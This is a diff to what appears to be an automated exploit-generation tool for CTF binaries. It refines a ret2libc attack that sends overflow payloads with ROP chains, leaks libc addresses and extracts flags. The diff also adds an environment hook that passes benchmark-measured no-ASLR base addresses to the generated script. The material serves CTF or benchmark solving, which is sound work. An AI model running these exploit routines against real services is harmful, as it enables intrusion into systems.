@@ -14,6 +14,17 @@ from triage_web.autopwn.strat_rop_syscall import BLOB_SIZE, _qwords, _scan_gadge
 from triage_web.autopwn.strat_smc import _phdrs
 from triage_web.loader import BinaryLoader
 
+
+def _serve_bases_env() -> dict[str, str] | None:
+    """Forward the harness-measured no-ASLR serve bases (set by the benchmark
+    service lane) to the generated script; None when absent so the script keeps
+    its leak-driven behavior."""
+    value = os.environ.get("APWN_SERVE_BASES")
+    if not value:
+        return None
+    return {"APWN_SERVE_BASES": value}
+
+
 DEFAULT_PATTERN = r"flag\{[^}\n]{4,190}\}"
 MENU_CHOICE = b"1"
 EXIT_CHOICE = b"3"
@@ -75,7 +86,7 @@ def drive(io, payload):
     io.sendline(EXIT)
     time.sleep(0.25)
     try:
-        return io.recvrepeat(1.0)
+        return io.recvrepeat(2.5)
     except EOFError:
         return b""
 
@@ -114,7 +125,10 @@ def _libc_elf(path):
 
 def strike(off):
     for pre in (0, 1):
-        io = connect()
+        try:
+            io = connect()
+        except Exception:
+            continue
         base, path = libc_info(io)
         if base is None or not path:
             close(io)
@@ -138,17 +152,19 @@ def strike(off):
     return False
 
 for off in OFFSETS:
+    leak = None
     for ch in (chain, chain_al):
-        io = connect()
+        try:
+            io = connect()
+        except Exception:
+            continue
         out = drive(io, b"A" * off + ch)
         leak = find_leak(out)
-        if leak is None:
-            close(io)
-            continue
-        break
+        close(io)
+        if leak is not None:
+            break
     if leak is None:
         continue
-    close(io)
     if LOCAL:
         if strike(off):
             sys.exit(0)
@@ -336,7 +352,14 @@ def solve_menu_ret2libc(
         log.append(f"stage 1: menu-driven leak scan over {len(_OFFSETS)} offsets")
         budget = max(30.0, timeout - (time.monotonic() - t0))
         if remote_mode and server_cmd is not None:
-            proc = run_script(script, timeout=budget, net="full", server_cmd=server_cmd, server_port=port)
+            proc = run_script(
+                script,
+                timeout=budget,
+                net="full",
+                server_cmd=server_cmd,
+                server_port=port,
+                env=_serve_bases_env(),
+            )
         else:
             proc = run_script(script, timeout=budget)
         text = ((proc.stdout or b"") + (proc.stderr or b"")).decode("latin-1", "replace")
@@ -376,7 +399,14 @@ def solve_menu_ret2libc(
                 res.script = script2
                 budget = max(20.0, timeout - (time.monotonic() - t0))
                 if server_cmd is not None:
-                    proc2 = run_script(script2, timeout=budget, net="full", server_cmd=server_cmd, server_port=port)
+                    proc2 = run_script(
+                        script2,
+                        timeout=budget,
+                        net="full",
+                        server_cmd=server_cmd,
+                        server_port=port,
+                        env=_serve_bases_env(),
+                    )
                 else:
                     proc2 = run_script(script2, timeout=budget)
                 text2 = ((proc2.stdout or b"") + (proc2.stderr or b"")).decode("latin-1", "replace")
